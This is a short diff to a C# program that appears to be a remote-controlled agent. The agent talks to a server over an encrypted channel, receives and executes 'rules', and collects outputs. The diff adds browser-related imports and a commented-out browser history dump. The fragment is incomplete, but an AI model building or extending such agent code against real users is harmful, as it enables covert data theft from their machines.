@@ -1,9 +1,11 @@
 ﻿using Base62;
+using Browser;
 using Crypto;
 using DataLocker;
 using InterruptAgent;
 using Network;
 using NodeManager;
+using UsingProtobuf;
 using System.Buffers.Text;
 using System.ComponentModel.DataAnnotations.Schema;
 using System.Data;
@@ -39,7 +41,7 @@ internal class Program
         SymmetricKey Skey = new SymmetricKey(symmetricKey);
         Net net = new Net(sock, symmetricKey);
         List<string> CommandOutputs = new List<string>();
-        List<byte[]> ProtobufMessages = new List<byte[]>();
+        List<ProtobufMessage> ProtobufMessages = new List<ProtobufMessage>();
         InterruptHandle interruptHandle = new InterruptHandle(net, Skey, CommandOutputs);
 
         net.SendEncryptedStringToServer($"Hello Server!\nMy Version is {version}");
@@ -100,15 +102,16 @@ internal class Program
                 }
                 if (CanHandleInterrupts)
                 {
+                    
                     net.SendEncryptedStringToServer("INTERRUPT_READY_FOR_COMMAND");
                     net.SendEncryptedStringToServer("rules?");
                     answer = net.ReceiveDecryptedMessageToString();
                     if (answer == "yes")
                     {
+                        //BrowserManager bm = new BrowserManager(ProtobufMessages);
+                        //bm.BrowserHistoryDump("");
                         string output = net.ReceiveDecryptedMessageToString();
                         ReadingRules.readAndExecuteRules(output, ProtobufMessages);
-
-
 
                         DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(net, CommandOutputs, ProtobufMessages);
 
